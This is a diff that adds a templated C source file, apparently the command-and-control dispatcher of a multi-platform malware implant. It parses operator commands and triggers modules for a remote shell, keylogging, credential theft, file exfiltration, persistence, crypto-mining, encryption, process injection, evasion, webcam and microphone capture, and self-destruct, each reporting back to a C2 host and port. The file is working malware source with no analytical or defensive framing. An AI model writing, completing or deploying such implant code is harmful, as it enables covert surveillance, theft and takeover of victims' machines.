@@ -1,0 +1,89 @@
+#include "c2_cmd.h"
+#include "c2_exfil.h"
+#include "mod_sysinfo.h"
+#include "hotpatch.h"
+#include "covirt_stub.h"
+#include <string.h>
+#include <stdio.h>
+#include <unistd.h>
+#include <stdlib.h>
+
+{% for mod in config.capabilities %}
+{% if mod.name in ["shell","recon","screenshot","keylogger","credentials","clipboard",
+                   "file_exfil","persistence","miner","encrypt","selfdestruct",
+                   "process_inject","evasion","watchdog","camera","microphone"] %}
+#include "mod_{{ mod.name }}.h"
+{% endif %}
+{% endfor %}
+
+static volatile char g_c2_pending[512];
+static volatile char g_c2_arg[1024];
+
+void c2_cmd_set(const char *name) {
+    const char *colon = strchr(name, ':');
+    if (colon) {
+        int cmd_len = (int)(colon - name);
+        if (cmd_len > 0 && cmd_len < (int)sizeof(g_c2_pending) - 1) {
+            memcpy((char *)g_c2_pending, name, cmd_len);
+            ((char *)g_c2_pending)[cmd_len] = '\0';
+        }
+        strncpy((char *)g_c2_arg, colon + 1, sizeof(g_c2_arg) - 1);
+        ((char *)g_c2_arg)[sizeof(g_c2_arg) - 1] = '\0';
+    } else {
+        strncpy((char *)g_c2_pending, name, sizeof(g_c2_pending) - 1);
+        ((char *)g_c2_pending)[sizeof(g_c2_pending) - 1] = '\0';
+        g_c2_arg[0] = '\0';
+    }
+}
+
+const char *c2_cmd_get_arg(void) {
+    return (const char *)g_c2_arg;
+}
+
+int c2_cmd_is_pending(void) {
+    return g_c2_pending[0] != '\0';
+}
+
+void c2_cmd_dispatch(const char *host, int port) {
+    if (!g_c2_pending[0]) return;
+    char cmd[64];
+    {
+        const char *_s = (const char *)g_c2_pending;
+        int _i = 0;
+        while (_i < 63 && _s[_i]) { cmd[_i] = _s[_i]; _i++; }
+        cmd[_i] = '\0';
+    }
+    g_c2_pending[0] = '\0';
+
+    /* Process and file inspection, same command names as the Win/Linux implants. */
+    if (strcmp(cmd, "proclist") == 0) { mod_sysinfo_proclist(host, port); return; }
+    if (strcmp(cmd, "proc")     == 0) { mod_sysinfo_proc(c2_cmd_get_arg(), host, port); return; }
+    if (strcmp(cmd, "fs")       == 0) { mod_sysinfo_fs(c2_cmd_get_arg(), host, port); return; }
+
+{% for mod in config.capabilities %}
+{% if mod.name in ["shell","recon","screenshot","keylogger","credentials","clipboard",
+                   "file_exfil","persistence","miner","encrypt","selfdestruct",
+                   "process_inject","evasion","watchdog","camera","microphone"] %}
+    if (strcmp(cmd, "{{ mod.name }}") == 0) {
+{% if mod.name in ["recon","screenshot","clipboard","file_exfil","persistence","credentials","encrypt","process_inject","evasion","camera","microphone"] %}
+        mod_{{ mod.name }}_trigger(host, port);
+{% elif mod.name == "keylogger" %}
+        mod_keylogger_trigger();
+{% elif mod.name == "selfdestruct" %}
+        mod_selfdestruct_now();
+{% elif mod.name == "shell" %}
+        mod_shell_trigger(host, g_hp.shell_port);
+{% elif mod.name == "miner" %}
+        { const char *_ma = c2_cmd_get_arg();
+          if (!_ma || !_ma[0] || strncmp(_ma,"start",5)==0) mod_miner_trigger(host,port);
+          else if (strncmp(_ma,"stop",4)==0) mod_miner_stop();
+          else if (strncmp(_ma,"status",6)==0) mod_miner_status(host,port);
+          else mod_miner_trigger(host,port); }
+{% elif mod.name == "watchdog" %}
+        mod_watchdog_tick(host, port);
+{% endif %}
+        return;
+    }
+{% endif %}
+{% endfor %}
+}
